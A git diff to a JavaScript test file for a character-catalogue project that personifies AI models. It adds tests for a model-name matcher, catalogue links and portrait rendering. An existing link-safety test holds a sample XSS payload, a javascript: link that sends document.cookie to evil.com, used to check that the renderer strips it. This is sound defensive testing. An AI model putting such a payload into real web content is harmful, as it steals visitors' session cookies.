@@ -5,6 +5,9 @@
  */
 import { test, describe } from 'node:test'
 import assert from 'node:assert/strict'
+import { execFileSync } from 'node:child_process'
+import { existsSync, readFileSync } from 'node:fs'
+import { fileURLToPath } from 'node:url'
 import {
   findUnsafeLinks,
   isWebUrl,
@@ -15,6 +18,92 @@ import {
 } from '../scripts/lib.mjs'
 
 const BASE = 'https://github.com/MJorgin/aigirls-commons/blob/main/characters/demo-girl/'
+
+describe('AIgirls 角色匹配器', () => {
+  const script = fileURLToPath(new URL('../skills/aigirls/scripts/match.mjs', import.meta.url))
+  const catalog = fileURLToPath(new URL('../site/data/characters.json', import.meta.url))
+  const lookup = (query, ...args) => JSON.parse(execFileSync(process.execPath, [script, query, '--catalog', catalog, ...args]))
+
+  test('常见版本名只匹配对应的模型家族', () => {
+    for (const [query, id] of [
+      ['DeepSeek R1', 'deepseek-whale-girl'],
+      ['deepseek-r1-0528', 'deepseek-whale-girl'],
+      ['Kimi K2.5', 'kimi-girl'],
+      ['GPT-4o-mini', 'gpt-dragon-girl'],
+      ['Claude Sonnet4.5', 'claude-girl'],
+      ['Qwen3.5', 'qwen-daxiaojie'],
+      ['MetaLlama3.1', 'llama-girl'],
+    ]) {
+      const { matches } = lookup(query)
+      assert.deepEqual(matches.map(m => [m.id, m.match]), [[id, 'model-family']], query)
+    }
+  })
+
+  test('连写工具名保留多种形象和相关模型，角色名排在别名前', () => {
+    const { matches, relatedModel } = lookup('ClaudeCode', '--category', 'agent-harness')
+    assert.equal(matches[0].id, 'claude-code-claudia')
+    assert.equal(matches[0].match, 'name')
+    assert.ok(matches.some(m => m.id === 'claude-clawd' && m.match === 'alias'))
+    assert.ok(matches.some(m => m.id === 'dsh-agent-conductor' && m.match === 'alias'))
+    assert.equal(relatedModel.id, 'claude-girl')
+    assert.equal(lookup('ＱｗｅｎＣｏｄｅ').relatedModel.id, 'qwen-daxiaojie')
+    assert.equal(lookup('ClaudeCode娘').relatedModel.id, 'claude-girl')
+    assert.equal(lookup('Codex CLI').relatedModel.id, 'gpt-dragon-girl')
+    assert.equal(lookup('Open Code').matches[0].id, 'opencode-girl')
+  })
+
+  test('不跨类别匹配，也不把相似前缀、其他家族的版本名当作命中', () => {
+    assert.deepEqual(lookup('ClaudeCode', '--category', 'model'), { query: 'ClaudeCode', matches: [], relatedModel: null })
+    for (const query of ['ClaudeCode2', 'GPT-4office', 'Gemini Opus 3', 'Qwen R1', 'DeepSeek R1x']) {
+      assert.deepEqual(lookup(query).matches, [], query)
+    }
+  })
+
+  test('别名定位到的图鉴肖像和提示词可追溯到对应档案', () => {
+    const [seed] = lookup('豆包').matches
+    assert.equal(seed.id, 'seed-girl')
+    assert.ok(seed.portrait.image.endsWith('/portraits/doubao.webp'))
+    assert.ok(seed.portrait.credits.includes('docs/readme-art.md'))
+    const [codex] = lookup('Codex CLI').matches
+    assert.equal(codex.id, 'codex-girl')
+    assert.ok(codex.works.some(w => w.image?.endsWith('/codex-girl/gallery/proofreader.webp')))
+    assert.ok(codex.prompts.some(p => p.source.endsWith('/codex-girl/prompts/proofreader.md')))
+  })
+})
+
+describe('图鉴目录', () => {
+  const root = new URL('../', import.meta.url)
+  const { characters } = JSON.parse(readFileSync(new URL('site/data/characters.json', root), 'utf8'))
+
+  test('中英文首页均能进入所有档案与提示词，肖像文件和档案一致', () => {
+    for (const name of ['README.md', 'README.en.md']) {
+      const page = readFileSync(new URL(name, root), 'utf8')
+      const imageLinks = new Map(
+        [...page.matchAll(/<a href="([^"#]+)(?:#[^"]*)?">\s*<img src="([^"]+)"/g)]
+          .map(([, profile, src]) => [src, profile])
+      )
+      for (const { id, prompts, portrait } of characters) {
+        const profile = `./characters/${id}/README.md`
+        assert.ok(page.includes(profile), `${name} 缺少 ${profile}`)
+        for (const { id: file } of prompts) {
+          const link = `./characters/${id}/prompts/${file}.md`
+          assert.ok(page.includes(link), `${name} 缺少 ${link}`)
+        }
+        if (!portrait) continue
+        const path = './docs/images/portraits/' + new URL(portrait.image).pathname.split('/').at(-1)
+        assert.ok(existsSync(new URL(path, root)), path)
+        assert.equal(imageLinks.get(path), profile, `${name} 肖像与 ${id} 档案不对应`)
+      }
+    }
+  })
+
+  test('提示词里的相对链接从 prompts 子目录解析', () => {
+    const whale = characters.find(c => c.id === 'deepseek-whale-girl')
+    const { html } = whale.prompts.find(p => p.id === 'turnaround')
+    assert.ok(html.includes('/main/characters/deepseek-whale-girl/sheet/turnaround.webp'))
+    assert.ok(html.includes('/main/docs/images/portraits/deepseek.webp'))
+  })
+})
 
 /* ------------------------------------------------------------- safeHref */
 
@@ -63,6 +152,11 @@ describe('safeHref', () => {
 /* -------------------------------------------------------- renderMarkdown */
 
 describe('renderMarkdown 链接安全', () => {
+  test('图鉴肖像只生成可追溯的文字链接，外部图片不自动加载', () => {
+    const html = renderMarkdown('![鲸鱼娘](../../docs/images/portraits/deepseek.webp)', { linkBase: BASE })
+    assert.equal(html, '<p><a href="https://github.com/MJorgin/aigirls-commons/blob/main/docs/images/portraits/deepseek.webp" rel="noreferrer">鲸鱼娘</a></p>')
+  })
+
   test('不安全协议的链接退化成纯文本，不产生 href', () => {
     const html = renderMarkdown("[点我](javascript:location='//evil.com/?c='+document.cookie)")
     assert.ok(!html.includes('href'), html)
